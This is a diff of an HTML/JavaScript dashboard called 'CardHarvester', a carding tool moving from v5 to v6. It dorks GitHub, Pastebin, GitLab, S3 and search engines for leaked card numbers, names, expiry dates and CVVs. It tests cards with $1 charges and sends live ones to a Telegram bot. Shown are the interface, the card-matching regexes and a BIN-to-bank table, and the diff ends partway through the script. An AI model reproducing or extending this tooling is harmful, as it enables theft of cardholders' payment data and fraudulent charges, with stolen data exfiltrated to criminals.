@@ -1,319 +1,551 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="en" data-theme="dark">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>CardHarvester v5 — Auto-Check + Telegram Live</title>
+    <title>CardHarvester v6 — Full Arsenal</title>
     <style>
         :root {
-            --bg: #0a0e14; --surface: #12171f; --border: #1e2733; --text: #c9d1d9;
-            --muted: #6e7681; --blue: #58a6ff; --green: #3fb950; --red: #f85149;
-            --orange: #d2991d; --purple: #a371f7; --cyan: #39d2c0; --pink: #f778ba;
+            --bg:#0a0e14;--surface:#12171f;--border:#1e2733;--text:#c9d1d9;
+            --muted:#6e7681;--blue:#58a6ff;--green:#3fb950;--red:#f85149;
+            --orange:#d2991d;--purple:#a371f7;--cyan:#39d2c0;--pink:#f778ba;
         }
-        * { margin:0;padding:0;box-sizing:border-box; }
-        body {
-            background:var(--bg); color:var(--text);
-            font-family:'Fira Code','SF Mono',monospace; font-size:12px;
-            min-height:100vh; padding:16px;
+        [data-theme="light"] {
+            --bg:#f0f2f5;--surface:#ffffff;--border:#d0d7de;--text:#1f2328;
+            --muted:#656d76;--blue:#0969da;--green:#1a7f37;--red:#cf222e;
+            --orange:#9a6700;--purple:#8250df;--cyan:#1b7c83;--pink:#bf3989;
         }
-        .header {
-            display:flex; justify-content:space-between; align-items:center;
-            padding:14px 20px; background:var(--surface); border:1px solid var(--border);
-            border-radius:10px; margin-bottom:14px; flex-wrap:wrap; gap:10px;
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{
+            background:var(--bg);color:var(--text);
+            font-family:'Fira Code','SF Mono',monospace;font-size:11px;
+            min-height:100vh;padding:12px;transition:background 0.3s,color 0.3s;
         }
-        .header h1 { color:var(--blue); font-size:16px; }
-        .version { color:var(--purple); font-size:10px; margin-left:6px; }
-        .status-pill {
-            padding:5px 12px; border-radius:14px; font-size:10px; font-weight:600;
-            background:var(--surface); border:1px solid var(--border);
+        .header{
+            display:flex;justify-content:space-between;align-items:center;
+            padding:12px 18px;background:var(--surface);border:1px solid var(--border);
+            border-radius:10px;margin-bottom:10px;flex-wrap:wrap;gap:8px;
         }
-        .status-pill.idle { color:var(--muted); border-color:var(--border); }
-        .status-pill.running { color:var(--green); border-color:var(--green); animation:pulse-text 1s infinite; }
-        .status-pill.checking { color:var(--orange); border-color:var(--orange); }
-        .status-pill.live { color:var(--cyan); border-color:var(--cyan); }
-        @keyframes pulse-text { 0%,100%{opacity:1} 50%{opacity:0.5} }
-        
-        .layout { display:grid; grid-template-columns:1fr 1fr; gap:14px; }
-        .panel { background:var(--surface); border:1px solid var(--border); border-radius:10px; padding:14px; }
-        .panel.full { grid-column:1/-1; }
-        .panel-header {
-            display:flex; justify-content:space-between; align-items:center;
-            margin-bottom:10px; padding-bottom:8px; border-bottom:1px solid var(--border);
+        .header h1{color:var(--blue);font-size:15px;}
+        .header .ver{color:var(--purple);font-size:9px;margin-left:4px;}
+        .status-pill{
+            padding:4px 10px;border-radius:12px;font-size:9px;font-weight:600;
+            background:var(--surface);border:1px solid var(--border);
         }
-        .panel-header h3 { font-size:11px; text-transform:uppercase; letter-spacing:2px; }
+        .status-pill.idle{color:var(--muted)}
+        .status-pill.running{color:var(--green);border-color:var(--green);animation:pulse-text 1s infinite}
+        .status-pill.checking{color:var(--orange);border-color:var(--orange)}
+        @keyframes pulse-text{0%,100%{opacity:1}50%{opacity:0.5}}
         
-        .btn {
-            padding:7px 14px; border-radius:6px; border:1px solid var(--border);
-            cursor:pointer; font-family:inherit; font-size:10px; font-weight:600;
-            white-space:nowrap; transition:all 0.15s;
+        .main-grid{display:grid;grid-template-columns:280px 1fr 300px;gap:10px;}
+        .panel{background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:10px;}
+        .panel.full{grid-column:1/-1}
+        .panel-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;padding-bottom:6px;border-bottom:1px solid var(--border);}
+        .panel-head h3{font-size:10px;text-transform:uppercase;letter-spacing:1.5px;}
+        
+        .btn{
+            padding:5px 10px;border-radius:5px;border:1px solid var(--border);
+            cursor:pointer;font-family:inherit;font-size:9px;font-weight:600;
+            white-space:nowrap;transition:all 0.15s;background:var(--surface);color:var(--text);
         }
-        .btn-primary { background:#1a7f37; border-color:#2ea043; color:#fff; }
-        .btn-primary:hover:not(:disabled) { background:#238636; }
-        .btn-primary:disabled { opacity:0.4; cursor:not-allowed; }
-        .btn-danger { background:#8b1e1e; border-color:#da3633; color:#fff; }
-        .btn-cyan { background:#1a5c55; border-color:#39d2c0; color:#fff; }
-        .btn-purple { background:#4c2882; border-color:#6e40c9; color:#fff; }
-        .btn-pink { background:#6b2145; border-color:#f778ba; color:#fff; }
+        .btn:hover{filter:brightness(1.2)}
+        .btn-p{background:#1a7f37;border-color:#2ea043;color:#fff}
+        .btn-r{background:#8b1e1e;border-color:#da3633;color:#fff}
+        .btn-c{background:#1a5c55;border-color:#39d2c0;color:#fff}
+        .btn-purple{background:#4c2882;border-color:#6e40c9;color:#fff}
+        .btn-pink{background:#6b2145;border-color:#f778ba;color:#fff}
+        .btn-sm{padding:3px 7px;font-size:8px}
         
-        .stats-row { display:flex; gap:10px; flex-wrap:wrap; margin:8px 0; }
-        .stat-mini {
-            text-align:center; padding:8px 12px; background:var(--bg);
-            border-radius:6px; min-width:60px; flex:1;
+        .stats-bar{display:flex;gap:6px;flex-wrap:wrap;margin:6px 0}
+        .stat-m{
+            text-align:center;padding:6px 8px;background:var(--bg);border-radius:5px;
+            min-width:50px;flex:1;
         }
-        .stat-mini .val { font-size:20px; font-weight:700; }
-        .stat-mini .lbl { font-size:8px; color:var(--muted); text-transform:uppercase; }
-        .val.green { color:var(--green); }
-        .val.red { color:var(--red); }
-        .val.cyan { color:var(--cyan); }
-        .val.orange { color:var(--orange); }
+        .stat-m .v{font-size:18px;font-weight:700}
+        .stat-m .l{font-size:7px;color:var(--muted);text-transform:uppercase}
+        .v.g{color:var(--green)}.v.r{color:var(--red)}.v.c{color:var(--cyan)}.v.o{color:var(--orange)}
         
-        .card-scroll { max-height:350px; overflow-y:auto; }
-        table { width:100%; border-collapse:collapse; font-size:10px; }
-        th {
-            text-align:left; padding:5px 6px; font-size:9px; text-transform:uppercase;
-            letter-spacing:1px; color:var(--muted); border-bottom:2px solid var(--border);
-            position:sticky; top:0; background:var(--surface); z-index:5;
+        .scroll{max-height:250px;overflow-y:auto}
+        .scroll-lg{max-height:350px;overflow-y:auto}
+        table{width:100%;border-collapse:collapse;font-size:9px}
+        th{text-align:left;padding:4px 5px;font-size:8px;text-transform:uppercase;letter-spacing:0.5px;color:var(--muted);border-bottom:2px solid var(--border);position:sticky;top:0;background:var(--surface);z-index:5}
+        td{padding:4px 5px;border-bottom:1px solid var(--border)}
+        tr:hover{background:var(--bg)}
+        
+        .badge{font-size:7px;padding:1px 5px;border-radius:7px;font-weight:600}
+        .badge-live{background:#1a3d24;color:var(--green)}
+        .badge-dead{background:#3d1a1a;color:var(--red)}
+        .badge-sent{background:#1a2d4a;color:var(--blue)}
+        .badge-visa{background:#1a2d4a;color:#58a6ff}
+        .badge-mc{background:#2d1a1a;color:#f85149}
+        .badge-amex{background:#1a3d24;color:#3fb950}
+        
+        .log-box{background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:6px;height:220px;overflow-y:auto;font-size:8px}
+        .log-e{padding:1px 0;border-bottom:1px solid #ffffff05}
+        .log-e .ts{color:var(--muted);margin-right:4px}
+        .log-e.ok{color:var(--green)}.log-e.err{color:var(--red)}.log-e.warn{color:var(--orange)}.log-e.info{color:var(--cyan)}.log-e.tg{color:var(--pink)}
+        
+        input,select,textarea{
+            background:var(--bg);border:1px solid var(--border);color:var(--text);
+            padding:5px 7px;border-radius:4px;font-family:inherit;font-size:9px;width:100%;
         }
-        td { padding:5px 6px; border-bottom:1px solid var(--border); }
-        tr:hover { background:var(--bg); }
+        input:focus,select:focus,textarea:focus{outline:none;border-color:var(--blue)}
+        .cfg-row{display:flex;gap:5px;align-items:center;margin-bottom:4px}
+        .cfg-row label{font-size:8px;color:var(--muted);min-width:50px}
+        .cfg-row input,.cfg-row select{flex:1}
+        textarea{resize:vertical;min-height:40px;font-size:8px}
         
-        .badge { font-size:8px; padding:2px 6px; border-radius:8px; font-weight:600; }
-        .badge-live { background:#1a3d24; color:var(--green); }
-        .badge-dead { background:#3d1a1a; color:var(--red); }
-        .badge-charged { background:#2d1a3d; color:var(--purple); }
-        .badge-sent { background:#1a2d4a; color:var(--blue); }
-        .badge-visa { background:#1a2d4a; color:#58a6ff; }
-        .badge-mc { background:#2d1a1a; color:#f85149; }
-        .badge-amex { background:#1a3d24; color:#3fb950; }
+        .pulse-d{width:5px;height:5px;border-radius:50%;display:inline-block;margin-right:3px}
+        .pulse-d.live{background:var(--green);animation:pulse 1.5s infinite}
+        @keyframes pulse{0%,100%{opacity:1}50%{opacity:0.2}}
         
-        .log-box {
-            background:var(--bg); border:1px solid var(--border); border-radius:8px;
-            padding:8px; height:250px; overflow-y:auto; font-size:9px;
-        }
-        .log-entry { padding:2px 0; border-bottom:1px solid #ffffff05; }
-        .log-entry .ts { color:var(--muted); margin-right:6px; }
-        .log-entry.ok { color:var(--green); }
-        .log-entry.err { color:var(--red); }
-        .log-entry.warn { color:var(--orange); }
-        .log-entry.info { color:var(--cyan); }
-        .log-entry.tg { color:var(--pink); }
+        ::-webkit-scrollbar{width:3px}
+        ::-webkit-scrollbar-track{background:var(--bg)}
+        ::-webkit-scrollbar-thumb{background:var(--border);border-radius:2px}
         
-        input, select {
-            background:var(--bg); border:1px solid var(--border); color:var(--text);
-            padding:6px 8px; border-radius:4px; font-family:inherit; font-size:10px;
-        }
-        input:focus { outline:none; border-color:var(--blue); }
+        .tag{display:inline-block;padding:2px 6px;margin:1px;border-radius:3px;font-size:7px;background:var(--bg);border:1px solid var(--border);cursor:pointer}
+        .tag.active{background:var(--blue);color:#fff;border-color:var(--blue)}
+        .tag:hover{border-color:var(--green)}
         
-        .config-row { display:flex; gap:8px; align-items:center; margin-bottom:6px; }
-        .config-row label { font-size:9px; color:var(--muted); min-width:60px; }
-        .config-row input { flex:1; }
+        .progress-wrap{margin:4px 0}
+        .progress-bar{height:4px;background:var(--border);border-radius:2px;overflow:hidden}
+        .progress-fill{height:100%;background:var(--green);transition:width 0.3s;border-radius:2px;width:0%}
         
-        .pulse-dot { width:6px;height:6px;border-radius:50%;display:inline-block;margin-right:4px; }
-        .pulse-dot.live { background:var(--green); animation:pulse 1.5s infinite; }
-        .pulse-dot.dead { background:var(--red); }
-        @keyframes pulse { 0%,100%{opacity:1} 50%{opacity:0.2} }
-        
-        ::-webkit-scrollbar { width:4px; }
-        ::-webkit-scrollbar-track { background:var(--bg); }
-        ::-webkit-scrollbar-thumb { background:var(--border); border-radius:2px; }
-        
-        .split-panel { display:grid; grid-template-columns:1fr 1fr; gap:14px; }
-        @media(max-width:900px){ .split-panel{grid-template-columns:1fr;} .layout{grid-template-columns:1fr;} }
+        @media(max-width:1100px){.main-grid{grid-template-columns:1fr}}
     </style>
 </head>
 <body>
 
 <div class="header">
-    <div style="display:flex;align-items:center;gap:10px;">
+    <div style="display:flex;align-items:center;gap:8px;">
         <span class="status-pill idle" id="statusPill">● IDLE</span>
-        <h1>CardHarvester v5<span class="version">auto-check + tg live</span></h1>
+        <h1>CardHarvester v6<span class="ver">name+number+mm/yy+cvv</span></h1>
     </div>
-    <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
-        <span style="font-size:9px;color:var(--muted);">Pipeline: Harvest → Check → Charge → Telegram</span>
-        <span class="pulse-dot" id="tgDot" style="background:var(--red);"></span>
-        <span style="font-size:9px;color:var(--muted);" id="tgStatus">TG: Off</span>
-    </div>
-</div>
-
-<!-- Pipeline Overview -->
-<div class="panel full" style="margin-bottom:12px;">
-    <div class="stats-row">
-        <div class="stat-mini"><div class="val" id="sHarvested">0</div><div class="lbl">Harvested</div></div>
-        <div class="stat-mini"><div class="val orange" id="sPending">0</div><div class="lbl">Pending Check</div></div>
-        <div class="stat-mini"><div class="val" id="sChecked">0</div><div class="lbl">Checked</div></div>
-        <div class="stat-mini"><div class="val green" id="sLive">0</div><div class="lbl">Live (Charged $1)</div></div>
-        <div class="stat-mini"><div class="val red" id="sDead">0</div><div class="lbl">Dead/Declined</div></div>
-        <div class="stat-mini"><div class="val cyan" id="sSent">0</div><div class="lbl">Sent to TG</div></div>
-        <div class="stat-mini"><div class="val" id="sBalance">$0</div><div class="lbl">Est. Available</div></div>
-    </div>
-    <div style="display:flex;gap:8px;align-items:center;">
-        <span style="font-size:9px;color:var(--muted);">Auto-Check:</span>
-        <input type="checkbox" id="autoCheck" checked style="accent-color:var(--green);">
-        <span style="font-size:9px;color:var(--muted);margin-right:16px;">On Harvest</span>
-        <span style="font-size:9px;color:var(--muted);">Auto-Telegram:</span>
-        <input type="checkbox" id="autoTelegram" checked style="accent-color:var(--pink);">
-        <span style="font-size:9px;color:var(--muted);">Live Cards Only</span>
+    <div style="display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+        <span style="font-size:8px;color:var(--muted)">Pipeline: Dork → Harvest → Check → Charge → TG</span>
+        <span class="pulse-d" id="tgDot" style="background:var(--red)"></span>
+        <span style="font-size:8px;color:var(--muted)" id="tgStatus">TG:Off</span>
+        <button class="btn btn-sm" onclick="toggleTheme()" title="Toggle Theme">🌓</button>
+        <button class="btn btn-sm" onclick="testSound()" title="Test Alert">🔔</button>
+        <span style="font-size:7px;color:var(--muted)" id="schedStatus">⏸</span>
     </div>
 </div>
 
-<div class="layout">
-    <!-- LEFT COLUMN -->
+<!-- Stats Bar -->
+<div class="panel full">
+    <div class="stats-bar">
+        <div class="stat-m"><div class="v" id="sHarvested">0</div><div class="l">Harvested</div></div>
+        <div class="stat-m"><div class="v o" id="sPending">0</div><div class="l">Pending</div></div>
+        <div class="stat-m"><div class="v" id="sChecked">0</div><div class="l">Checked</div></div>
+        <div class="stat-m"><div class="v g" id="sLive">0</div><div class="l">Live $1</div></div>
+        <div class="stat-m"><div class="v r" id="sDead">0</div><div class="l">Dead</div></div>
+        <div class="stat-m"><div class="v c" id="sSent">0</div><div class="l">Sent TG</div></div>
+        <div class="stat-m"><div class="v" id="sBalance">$0</div><div class="l">Est. Available</div></div>
+        <div class="stat-m"><div class="v" id="sDorkHits">0</div><div class="l">Dork Hits</div></div>
+        <div class="stat-m"><div class="v" id="sUnique">0</div><div class="l">Unique Sources</div></div>
+    </div>
+    <div style="display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+        <span style="font-size:8px;color:var(--muted)">Auto-Check:</span>
+        <input type="checkbox" id="autoCheck" checked style="width:auto;accent-color:var(--green)">
+        <span style="font-size:8px;color:var(--muted)">Auto-TG:</span>
+        <input type="checkbox" id="autoTelegram" checked style="width:auto;accent-color:var(--pink)">
+        <span style="font-size:8px;color:var(--muted)">Sound:</span>
+        <input type="checkbox" id="soundOn" checked style="width:auto;accent-color:var(--orange)">
+        <span style="font-size:8px;color:var(--muted)">CORS Proxy:</span>
+        <input type="text" id="corsProxy" value="https://api.allorigins.win/raw?url=" style="width:180px;font-size:7px">
+        <span style="font-size:8px;color:var(--muted)">Schedule (min):</span>
+        <input type="number" id="schedMin" value="30" style="width:50px;font-size:8px" min="5" max="1440">
+        <button class="btn btn-sm" id="schedBtn" onclick="toggleScheduler()">▶ Scheduler</button>
+    </div>
+    <div style="font-size:9px;color:var(--green);margin-top:4px;text-align:center;">
+        📄 DUMP FORMAT: <strong>Cardholder Name | Card Number | Expiry (MM/YY) | CVV</strong>
+    </div>
+</div>
+
+<div class="main-grid">
+    <!-- LEFT: Sources, Dorks, Config -->
     <div>
-        <!-- Harvest Controls -->
         <div class="panel">
-            <div class="panel-header">
-                <h3 style="color:var(--blue);">🔍 Harvest Sources</h3>
-                <button class="btn btn-primary" id="harvestBtn" onclick="startHarvest()">▶ HARVEST</button>
-            </div>
-            <div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:8px;">
-                <label style="font-size:9px;color:var(--green);"><input type="checkbox" checked data-src="github"> GitHub</label>
-                <label style="font-size:9px;color:var(--muted);"><input type="checkbox" checked data-src="pastebin"> Pastebin</label>
-                <label style="font-size:9px;color:var(--muted);"><input type="checkbox" checked data-src="gitlab"> GitLab</label>
-                <label style="font-size:9px;color:var(--muted);"><input type="checkbox" data-src="telegram"> TG Dumps</label>
-                <label style="font-size:9px;color:var(--muted);"><input type="checkbox" data-src="forums"> Forums</label>
-                <label style="font-size:9px;color:var(--muted);"><input type="checkbox" data-src="s3"> S3 Buckets</label>
-            </div>
-            <div class="config-row">
-                <label>Keywords:</label>
-                <input type="text" id="keywords" value="payment,stripe,billing,card,config,secret,env,credentials">
-            </div>
-            <div class="config-row">
-                <label>Pages:</label>
-                <input type="number" id="maxPages" value="3" style="width:60px;">
-                <label>Delay:</label>
-                <input type="number" id="reqDelay" value="250" style="width:60px;">ms
+            <div class="panel-head"><h3 style="color:var(--blue)">🔍 Sources</h3></div>
+            <div style="display:flex;flex-wrap:wrap;gap:2px;margin-bottom:8px">
+                <span class="tag active" data-src="github" onclick="toggleTag(this)">GitHub</span>
+                <span class="tag active" data-src="pastebin" onclick="toggleTag(this)">Pastebin</span>
+                <span class="tag active" data-src="gitlab" onclick="toggleTag(this)">GitLab</span>
+                <span class="tag" data-src="telegram" onclick="toggleTag(this)">TG Dumps</span>
+                <span class="tag" data-src="forums" onclick="toggleTag(this)">Forums</span>
+                <span class="tag" data-src="s3" onclick="toggleTag(this)">S3 Buckets</span>
+                <span class="tag active" data-src="google_dork" onclick="toggleTag(this)">Google Dork</span>
+                <span class="tag" data-src="publicwww" onclick="toggleTag(this)">PublicWWW</span>
+                <span class="tag" data-src="cors_pastebin" onclick="toggleTag(this)">Pastebin Real</span>
             </div>
         </div>
         
-        <!-- Harvested Cards Table -->
         <div class="panel">
-            <div class="panel-header">
-                <h3 style="color:var(--orange);">📦 Fresh Harvest</h3>
-                <button class="btn btn-cyan" onclick="checkAllPending()">Check All</button>
+            <div class="panel-head"><h3 style="color:var(--orange)">🎯 Dork Keywords</h3></div>
+            <textarea id="keywords" rows="3">stripe secret_key, billing card_number, payment config, STRIPE_SECRET, sk_live, cvc exp_month, card number cvv, credentials payment, env CARD, backup payment method</textarea>
+            <div style="margin-top:4px">
+                <span style="font-size:7px;color:var(--muted)">GitHub File Dorks:</span>
+                <div style="display:flex;flex-wrap:wrap;gap:2px;margin-top:2px">
+                    <span class="tag active" data-dork="filename:.env" onclick="toggleTag(this)">.env</span>
+                    <span class="tag active" data-dork="filename:config.json" onclick="toggleTag(this)">config.json</span>
+                    <span class="tag active" data-dork="filename:credentials" onclick="toggleTag(this)">credentials</span>
+                    <span class="tag active" data-dork="filename:secrets" onclick="toggleTag(this)">secrets</span>
+                    <span class="tag" data-dork="filename:stripe.php" onclick="toggleTag(this)">stripe.php</span>
+                    <span class="tag" data-dork="filename:billing.yaml" onclick="toggleTag(this)">billing.yaml</span>
+                    <span class="tag" data-dork="filename:settings.py" onclick="toggleTag(this)">settings.py</span>
+                    <span class="tag" data-dork="filename:appsettings.json" onclick="toggleTag(this)">appsettings.json</span>
+                </div>
             </div>
-            <div class="card-scroll">
+            <div class="cfg-row" style="margin-top:4px">
+                <label>Max Pages:</label>
+                <input type="number" id="maxPages" value="4" style="width:50px">
+                <label>Delay(ms):</label>
+                <input type="number" id="reqDelay" value="200" style="width:60px">
+            </div>
+        </div>
+        
+        <div class="panel">
+            <div class="panel-head"><h3 style="color:var(--pink)">📡 Telegram</h3></div>
+            <div class="cfg-row"><label>Token:</label><input type="text" id="tgToken" placeholder="123456:ABC-DEF..."></div>
+            <div class="cfg-row"><label>Chat ID:</label><input type="text" id="tgChatId" placeholder="-100123..."></div>
+            <div style="display:flex;gap:4px;margin-top:4px">
+                <button class="btn btn-pink btn-sm" onclick="testTelegram()">Test TG</button>
+                <button class="btn btn-purple btn-sm" onclick="sendLiveToTelegram()">📤 Send Live</button>
+            </div>
+        </div>
+        
+        <button class="btn btn-p" style="width:100%;padding:10px;font-size:13px;margin-top:6px" id="harvestBtn" onclick="startHarvest()">🚀 FULL HARVEST</button>
+        <div style="display:flex;gap:4px;margin-top:4px">
+            <button class="btn btn-c btn-sm" style="flex:1" onclick="checkAllPending()">⚡ Check All</button>
+            <button class="btn btn-sm" style="flex:1" onclick="dumpCards()">📥 Dump TXT</button>
+            <button class="btn btn-sm" style="flex:1" onclick="dumpCards('json')">JSON</button>
+            <button class="btn btn-sm" style="flex:1" onclick="dumpCards('csv')">CSV</button>
+            <button class="btn btn-sm" style="flex:1" onclick="dumpCards('sql')">SQL</button>
+        </div>
+        <div class="progress-wrap" style="margin-top:6px">
+            <div class="progress-bar"><div class="progress-fill" id="progFill"></div></div>
+            <div style="font-size:7px;color:var(--muted);margin-top:1px" id="progLabel">Ready</div>
+        </div>
+    </div>
+    
+    <!-- CENTER: Tables -->
+    <div>
+        <div class="panel">
+            <div class="panel-head"><h3 style="color:var(--orange)">📦 Harvested Cards</h3></div>
+            <div class="scroll-lg">
                 <table>
-                    <thead><tr><th>#</th><th>Card</th><th>Expiry</th><th>CVV</th><th>Brand</th><th>Status</th></tr></thead>
-                    <tbody id="harvestBody">
-                        <tr><td colspan="6" style="text-align:center;color:var(--muted);padding:20px;">No cards harvested yet.</td></tr>
-                    </tbody>
+                    <thead><tr><th>#</th><th>Name</th><th>Card</th><th>Exp</th><th>CVV</th><th>Brand</th><th>Status</th></tr></thead>
+                    <tbody id="harvestBody"><tr><td colspan="7" style="text-align:center;color:var(--muted);padding:15px">No cards yet</td></tr></tbody>
+                </table>
+            </div>
+        </div>
+        <div class="panel" style="margin-top:8px">
+            <div class="panel-head"><h3 style="color:var(--green)">✅ Checker — $1 Charge</h3></div>
+            <div class="scroll-lg">
+                <table>
+                    <thead><tr><th>#</th><th>Name</th><th>Card</th><th>Exp</th><th>Charge</th><th>Response</th><th>TG</th></tr></thead>
+                    <tbody id="checkerBody"><tr><td colspan="7" style="text-align:center;color:var(--muted);padding:15px">Checked cards here</td></tr></tbody>
                 </table>
             </div>
         </div>
     </div>
     
-    <!-- RIGHT COLUMN -->
+    <!-- RIGHT: Logs + History -->
     <div>
-        <!-- Checker + Live Cards -->
         <div class="panel">
-            <div class="panel-header">
-                <h3 style="color:var(--green);">✅ Card Checker — $1 Charge</h3>
-                <div style="display:flex;gap:4px;">
-                    <button class="btn btn-purple" onclick="checkAllPending()">Charge All</button>
-                    <button class="btn btn-pink" onclick="sendLiveToTelegram()">📤 Send Live to TG</button>
-                </div>
-            </div>
-            <div class="card-scroll" style="max-height:300px;">
-                <table>
-                    <thead><tr><th>#</th><th>Card</th><th>Expiry</th><th>Charge</th><th>Response</th><th>TG</th></tr></thead>
-                    <tbody id="checkerBody">
-                        <tr><td colspan="6" style="text-align:center;color:var(--muted);padding:20px;">Checked cards appear here.</td></tr>
-                    </tbody>
-                </table>
-            </div>
+            <div class="panel-head"><h3 style="color:var(--cyan)">📋 Live Log</h3><button class="btn btn-sm" onclick="document.getElementById('logBox').innerHTML=''">Clear</button></div>
+            <div class="log-box" id="logBox"><div class="log-e info"><span class="ts">--:--:--</span>v6 initialized</div></div>
         </div>
-        
-        <!-- Telegram Config + Logs -->
-        <div class="panel">
-            <div class="panel-header">
-                <h3 style="color:var(--pink);">📡 Telegram Bot Config</h3>
-                <button class="btn btn-pink" onclick="testTelegram()">Test TG</button>
-            </div>
-            <div class="config-row">
-                <label>Bot Token:</label>
-                <input type="text" id="tgToken" placeholder="123456:ABC-DEF1234ghikl-zyx57W2v1u123ew11">
-            </div>
-            <div class="config-row">
-                <label>Chat ID:</label>
-                <input type="text" id="tgChatId" placeholder="-1001234567890">
-            </div>
-            <div class="log-box" id="logBox" style="height:180px;">
-                <div class="log-entry info"><span class="ts">--:--:--</span>Ready. Set TG credentials to enable live forwarding.</div>
-            </div>
+        <div class="panel" style="margin-top:8px">
+            <div class="panel-head"><h3 style="color:var(--purple)">📜 History</h3><button class="btn btn-sm" onclick="clearHistory()">Clear</button></div>
+            <div class="scroll" id="historyBox" style="font-size:8px;color:var(--muted)">No history</div>
+        </div>
+        <div class="panel" style="margin-top:8px">
+            <div class="panel-head"><h3 style="color:var(--orange)">🔧 Quick Actions</h3></div>
+            <button class="btn btn-r btn-sm" style="width:100%;margin-bottom:3px" onclick="checkAllPending()">💥 Charge All Pending ($1)</button>
+            <button class="btn btn-pink btn-sm" style="width:100%;margin-bottom:3px" onclick="dumpLiveCards()">📋 Copy Live to Clipboard</button>
+            <button class="btn btn-sm" style="width:100%" onclick="exportFullReport()">📊 Full Report</button>
         </div>
     </div>
 </div>
 
 <script>
-// ==================== ENGINE ====================
-const CARD_RE = /\b(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13}|6(?:011|5[0-9]{2})[0-9]{12}|(?:2131|1800|35[0-9]{3})[0-9]{11}|3(?:0[0-5]|[68][0-9])[0-9]{11}|62[0-9]{14,17})\b/g;
-const EXP_RE = /(?:exp|expiry|expiration|valid|thru)[\s:="']+(\d{1,2})\s*[\/\-]\s*(\d{2,4})|"exp_month"\s*[:=]\s*"?(\d{1,2})"?[\s,]*"exp_year"\s*[:=]\s*"?(\d{2,4})"?|(\d{1,2})\s*\/\s*(\d{2,4})/gi;
-const CVV_RE = /(?:cvv|cvc|cid|security[\s_]?code)[\s:="']+(\d{3,4})|"cvc"\s*[:=]\s*"?(\d{3,4})"?/gi;
-
+// ==================== EXPANDED BIN DATABASE ====================
 const BIN_DB = {
-    '4':{b:'Visa',t:'Credit',c:'US',i:'Various',level:'Classic'},
-    '51':{b:'Mastercard',t:'Credit',c:'US',i:'World',level:'World'},
-    '52':{b:'Mastercard',t:'Credit',c:'US',i:'Platinum',level:'Platinum'},
-    '53':{b:'Mastercard',t:'Credit',c:'US',i:'World Elite',level:'World Elite'},
-    '54':{b:'Mastercard',t:'Credit',c:'US',i:'Standard',level:'Standard'},
-    '55':{b:'Mastercard',t:'Credit',c:'US',i:'Standard',level:'Standard'},
-    '34':{b:'Amex',t:'Charge',c:'US',i:'American Express',level:'Premium'},
-    '37':{b:'Amex',t:'Charge',c:'US',i:'American Express',level:'Premium'},
-    '6011':{b:'Discover',t:'Credit',c:'US',i:'Discover Bank',level:'Standard'},
-    '65':{b:'Discover',t:'Debit',c:'US',i:'Discover Bank',level:'Standard'},
-    '35':{b:'JCB',t:'Credit',c:'JP',i:'JCB Co.',level:'Standard'},
-    '30':{b:'Diners',t:'Credit',c:'US',i:'Diners Club',level:'Standard'},
-    '36':{b:'Diners',t:'Credit',c:'US',i:'Diners Club',level:'Standard'},
-    '62':{b:'UnionPay',t:'Credit',c:'CN',i:'China UnionPay',level:'Standard'},
+    '4':{b:'Visa',t:'Credit',c:'US',i:'Various',l:'Classic'},
+    '400':{b:'Visa',t:'Credit',c:'US',i:'Chase',l:'Classic'},
+    '401':{b:'Visa',t:'Credit',c:'US',i:'Bank of America',l:'Classic'},
+    '402':{b:'Visa',t:'Credit',c:'US',i:'Wells Fargo',l:'Classic'},
+    '403':{b:'Visa',t:'Credit',c:'US',i:'Citibank',l:'Classic'},
+    '404':{b:'Visa',t:'Credit',c:'US',i:'Capital One',l:'Classic'},
+    '405':{b:'Visa',t:'Credit',c:'US',i:'US Bank',l:'Classic'},
+    '406':{b:'Visa',t:'Credit',c:'US',i:'PNC Bank',l:'Classic'},
+    '407':{b:'Visa',t:'Credit',c:'US',i:'TD Bank',l:'Classic'},
+    '408':{b:'Visa',t:'Credit',c:'US',i:'Barclays',l:'Classic'},
+    '409':{b:'Visa',t:'Credit',c:'US',i:'Discover',l:'Classic'},
+    '410':{b:'Visa',t:'Debit',c:'US',i:'Chase',l:'Debit'},
+    '411':{b:'Visa',t:'Debit',c:'US',i:'Wells Fargo',l:'Debit'},
+    '412':{b:'Visa',t:'Debit',c:'US',i:'Bank of America',l:'Debit'},
+    '414':{b:'Visa',t:'Credit',c:'US',i:'Citi',l:'Signature'},
+    '415':{b:'Visa',t:'Credit',c:'US',i:'Chase',l:'Signature'},
+    '418':{b:'Visa',t:'Credit',c:'US',i:'US Bank',l:'Platinum'},
+    '419':{b:'Visa',t:'Credit',c:'US',i:'Capital One',l:'Platinum'},
+    '420':{b:'Visa',t:'Business',c:'US',i:'Chase',l:'Business'},
+    '421':{b:'Visa',t:'Business',c:'US',i:'Bank of America',l:'Business'},
+    '422':{b:'Visa',t:'Business',c:'US',i:'Wells Fargo',l:'Business'},
+    '424':{b:'Visa',t:'Credit',c:'US',i:'Stripe Test',l:'Test'},
+    '426':{b:'Visa',t:'Credit',c:'US',i:'Various',l:'Classic'},
+    '427':{b:'Visa',t:'Credit',c:'GB',i:'Barclays UK',l:'Classic'},
+    '428':{b:'Visa',t:'Credit',c:'DE',i:'Deutsche Bank',l:'Classic'},
+    '429':{b:'Visa',t:'Credit',c:'FR',i:'BNP Paribas',l:'Classic'},
+    '430':{b:'Visa',t:'Credit',c:'ES',i:'Santander',l:'Classic'},
+    '431':{b:'Visa',t:'Credit',c:'IT',i:'UniCredit',l:'Classic'},
+    '432':{b:'Visa',t:'Credit',c:'NL',i:'ING',l:'Classic'},
+    '433':{b:'Visa',t:'Credit',c:'CH',i:'UBS',l:'Classic'},
+    '434':{b:'Visa',t:'Credit',c:'AU',i:'ANZ',l:'Classic'},
+    '435':{b:'Visa',t:'Credit',c:'CA',i:'RBC',l:'Classic'},
+    '436':{b:'Visa',t:'Credit',c:'CA',i:'TD Canada',l:'Classic'},
